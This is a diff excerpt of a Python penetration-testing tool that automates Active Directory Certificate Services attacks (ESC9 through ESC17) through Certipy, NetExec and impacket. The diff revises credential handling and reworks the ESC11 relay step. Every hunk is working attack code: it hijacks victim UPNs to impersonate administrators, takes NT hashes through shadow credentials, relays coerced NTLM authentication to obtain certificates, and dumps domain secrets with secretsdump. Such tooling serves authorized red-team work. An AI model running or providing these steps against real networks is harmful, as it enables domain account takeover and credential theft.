-    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u '{username}@{domain}' -p '{password}' -account {victim}")
+    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u '{username}@{domain}' {certipy_cred} -account {victim}")
     print(f"{msg} {cyan}{sha_cmd} {reset}")
     proc = subprocess.Popen(sha_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
     nt_hash = None
@@ -780,16 +900,16 @@ def run_esc9(template, ca):
     # Continue using nt_hash here
     victim2 = input(f"{cyan}[?] Which user would you like to exploit (ex: administrator): {reset}")
 
-    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim2}@{domain}")
+    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn '{victim2}@{domain}'")
     print(f"{msg}: {cyan}{up_cmd} {reset}")
     subprocess.call(up_cmd, shell=True)
     print(f"{green}[+] We have updated {red}{victim}{green} UPN to be {red}{victim2}{green} UPN, this will be cleaned up at the end{reset}")
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {victim}@{domain} -hashes {nt_hash} -ca {ca} -template {template}")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{victim}@{domain}' -hashes {nt_hash} -ca {ca} -template {template}")
     print(f"{msg}: {cyan}{req_cmd} {reset}")
     subprocess.call(req_cmd, shell=True)
 
-    rev_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim}@{domain}")
+    rev_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn '{victim}@{domain}'")
     print(f"{msg}: {cyan}{rev_cmd} {reset}")
     subprocess.call(rev_cmd, shell=True)
     print(f"{green}[+] Account permissions normal again for {red}{victim}{green} and {red}{victim2}{reset}")
@@ -803,7 +923,7 @@ def run_esc9(template, ca):
 def run_esc10():
     print(f"{green}[+] For this to work The StrongCertificateBindingEnforcement registry key needs to be set to {red}0{green}. However, as a normal user we cannot look at the registry key. This means we would just have to try the exploit{reset}")
     print(f"{green}[+] We also need full control over {red}{victim}{green} with {username}")
-    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u {username}@{domain} -p {password} -account {victim}")
+    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u '{username}@{domain}' {certipy_cred} -account {victim}")
     print(f"{msg}: {cyan}{sha_cmd} {reset}")
     proc = subprocess.Popen(sha_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
     nt_hash = None
@@ -821,16 +941,16 @@ def run_esc10():
         return None
 
     victim2 = input(f"{cyan}[?] Which user would you like to drop the hash for (ex: administrator): {reset}")
-    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim2}@{domain}")
+    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn '{victim2}@{domain}'")
     print(f"{msg}: {cyan}{up_cmd} {reset}")
     subprocess.call(up_cmd, shell=True)
     print(f"{green}[+] We have updated {red}{victim}{green} UPN to be {red}{victim2}{green} UPN, this will be cleaned up at the end{reset}")
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {victim}@{domain} -hashes {nt_hash} -ca {ca} -template user")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{victim}@{domain}' -hashes {nt_hash} -ca {ca} -template user")
     print(f"{msg}: {cyan}{req_cmd} {reset}")
     subprocess.call(req_cmd, shell=True)
 
-    rev_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim}@{domain}")
+    rev_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn '{victim}@{domain}'")
     print(f"{msg}: {cyan}{rev_cmd} {reset}")
     subprocess.call(rev_cmd, shell=True)
     print(f"{green}[+] Account permissions normal again for {red}{victim}{green} and {red}{victim2}{reset}")
@@ -842,7 +962,7 @@ def run_esc10():
 def run_esc10_2():
     print(f"{green}[+] For this to work The CertificateMappingMethods needs to be set to {red}0x4{green}. However, as a normal user we cannot look at the registry key. This means we would just have to try the exploit{reset}")
     print(f"{green}[+] We also need full control over {red}{victim}{green} with {username}")
-    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u {username}@{domain} -p {password} -account {victim}")
+    sha_cmd = add_proxy_opts(f"{CERTIPY} shadow auto -u '{username}@{domain}' {certipy_cred} -account {victim}")
     print(f"{msg} {cyan}{sha_cmd} {reset}")
     proc = subprocess.Popen(sha_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
     nt_hash = None
@@ -861,13 +981,13 @@ def run_esc10_2():
     nx = f"nxc smb {ip}"
     subprocess.call(nx, shell=True)
     victim1 = input(f"{cyan}[?] What user do you want to impersonate (ex: administrator): {reset}")
-    imp_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim1}")
+    imp_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn {victim1}")
     print(f"{msg} {cyan}{imp_cmd}{reset}")
     subprocess.call(imp_cmd, shell=True)
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {victim}@{domain} -hashes {nt_hash} -ca {ca} -template user")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{victim}@{domain}' -hashes {nt_hash} -ca {ca} -template user")
     print(f"{msg} {cyan}{req_cmd} {reset}")
     subprocess.call(req_cmd, shell=True)
-    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u {username}@{domain} -p {password} -user {victim} -upn {victim}")
+    up_cmd = add_proxy_opts(f"{CERTIPY} account update -u '{username}@{domain}' {certipy_cred} -user {victim} -upn {victim}")
     print(f"{msg} {cyan}{up_cmd} {reset}")
     subprocess.call(up_cmd, shell=True)
     a_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {victim1}.pfx -domain {domain} -dc-ip {ip}")
@@ -876,32 +996,39 @@ def run_esc10_2():
 
 def run_esc11(ca):
     print(f"{red}[!] Running certipy as sudo -E user due to relay listening{reset}")
-    target_ip = input(f"{cyan}[?] ADCS Endpoint IP (target that has http://xxx.xxx.xxx.xxx/certsrv/certnsh.asp): {reset}")
-    
-    print(f"""{red}[!] You need to do the following in another shell:
-        nxc smb <machine to coerce> -M coerce_plus -o LISTENER=<lhost> -o ALWAYS=True -o METHOD=<one of the following PetitPotam, DFSCoerce...""")
-    
-    relay_cmd = f"sudo -E {CERTIPY} relay -target rpc://{target_ip} -template DomainController -ca {ca} -template DomainController"
-    print(f"{msg}{relay_cmd}{reset}")
-    
-    # Only use Popen, not subprocess.call
-    proc = subprocess.Popen(relay_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
-    
-    pfx_file = None
+    relay_tmpl = args.relay_template
+    print(f"{green}[*] Using relay template: {cyan}{relay_tmpl}{reset}")
 
+    target_ip = input(f"{cyan}[?] ADCS Endpoint IP (RPC enrollment host): {reset}").strip()
+    coerce_ip = input(f"{cyan}[?] IP of machine being coerced (default: {ip}): {reset}").strip() or ip
+
+    subject_dn = resolve_machine_subject(coerce_ip)
+    target_url = normalize_relay_target(target_ip, scheme="rpc")
+
+    print(f"\n{red}[!] In another shell, run coercion against {coerce_ip}:")
+    print(f"    nxc smb {coerce_ip} -u {username} -p '<pass>' -M coerce_plus -o LISTENER=<your_ip> ALWAYS=true{reset}\n")
+
+    relay_cmd = f"sudo -E {CERTIPY} relay -target {target_url} -template {relay_tmpl} -ca {ca}"
+    if subject_dn:
+        relay_cmd += f" -subject '{subject_dn}'"
+    print(f"{msg}{relay_cmd}{reset}")
+
+    proc = subprocess.Popen(relay_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True)
+
+    pfx_file = None
     for line in proc.stdout:
         print(line.strip())
         match = re.search(r"Saved certificate and private key to '(.+\.pfx)'", line)
         if match:
             pfx_file = match.group(1)
-    
+
     proc.wait()
 
     if pfx_file:
         print(f"{green}[+] Detected saved PFX file: {pfx_file}{reset}")
-        auth_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {pfx_file}")
-        print(f"{msg}{auth_cmd}{reset}")
-        subprocess.call(auth_cmd, shell=True)
+        a_cmd = add_proxy_opts(f"{CERTIPY} auth -pfx {pfx_file}")
+        print(f"{msg}{a_cmd}{reset}")
+        subprocess.call(a_cmd, shell=True)
     else:
         print(f"{red}[-] Could not detect saved PFX file in certipy relay output. Please check manually.{reset}")
 
@@ -909,7 +1036,7 @@ def run_esc13(template, ca):
     print(f"{green}[*] Running ESC13 attack using Template: {template}, CA: {ca}{reset}")
     print(f"{yellow}[!] ESC13: Issuance policy linked to privileged group — cert grants group membership via TGT{reset}")
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -target {target} -dc-ip {ip} -template {template}")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -dc-ip {ip} -template {template} -key-size 4096")
     print(f"{msg} {cyan}{req_cmd}{reset}")
     subprocess.call(req_cmd, shell=True)
 
@@ -923,7 +1050,7 @@ def run_esc13(template, ca):
     os.environ["KRB5CCNAME"] = f"{username}.ccache"
     print(f"{green}[+] Set KRB5CCNAME={username}.ccache{reset}")
 
-    dcsync_cmd = f"impacket-secretsdump -k -no-pass -dc-ip {ip} -just-dc-user {victim} {domain}/{username}@{dc_fqdn}"
+    dcsync_cmd = f"impacket-secretsdump -k -no-pass -dc-ip {ip} -just-dc-user {victim} '{domain}/{username}@{dc_fqdn}'"
     print(f"{msg} {cyan}{dcsync_cmd}{reset}")
     subprocess.call(dcsync_cmd, shell=True)
 
@@ -931,7 +1058,7 @@ def run_esc15(template, ca):
     print(f"{green}[*] Running ESC15 attack using Template: {template}, CA: {ca}{reset}")
     print(f"{yellow}[!] ESC15: V1 schema template — injecting Client Auth application policy (CVE-2024-49019){reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd}{reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -941,7 +1068,7 @@ def run_esc15(template, ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim}{reset}")
         return
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -target {target} -dc-ip {ip} -template {template} -upn {victim} -sid {sid} -application-policies 1.3.6.1.5.5.7.3.2")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -dc-ip {ip} -template {template} -upn {victim} -sid {sid} -application-policies 1.3.6.1.5.5.7.3.2")
     print(f"{msg} {cyan}{req_cmd}{reset}")
     subprocess.call(req_cmd, shell=True)
 
@@ -953,7 +1080,7 @@ def run_esc16(ca):
     print(f"{green}[*] Running ESC16 attack using CA: {ca}{reset}")
     print(f"{yellow}[!] ESC16: SID extension disabled globally — UPN mapping abuse from any template{reset}")
 
-    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u {username}@{domain} -p {password} -dc-ip {ip} -user {victim} read")
+    sid_cmd = add_proxy_opts(f"{CERTIPY} account -u '{username}@{domain}' {certipy_cred} -dc-ip {ip} -user {victim} read")
     print(f"{msg} Getting victim SID with: {cyan}{sid_cmd}{reset}")
     sid = get_sid_from_command(sid_cmd)
 
@@ -963,7 +1090,7 @@ def run_esc16(ca):
         print(f"{red}[-] Failed to extract SID for victim user {victim}{reset}")
         return
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -target {target} -dc-ip {ip} -template User -upn {victim} -sid {sid}")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -dc-ip {ip} -template User -upn {victim} -sid {sid}")
     print(f"{msg} {cyan}{req_cmd}{reset}")
     subprocess.call(req_cmd, shell=True)
 
@@ -977,7 +1104,7 @@ def run_esc17(template, ca):
 
     dns_name = input(f"{cyan}[?] DNS hostname to impersonate (e.g., wsus.orion.local): {reset}")
 
-    req_cmd = add_proxy_opts(f"{CERTIPY} req -u {username}@{domain} -p {password} -ca {ca} -target {target} -dc-ip {ip} -template {template} -dns {dns_name}")
+    req_cmd = add_proxy_opts(f"{CERTIPY} req -u '{username}@{domain}' {certipy_cred} -ca {ca} -target {target} -dc-ip {ip} -template {template} -dns {dns_name}")
     print(f"{msg} {cyan}{req_cmd}{reset}")
     subprocess.call(req_cmd, shell=True)
 
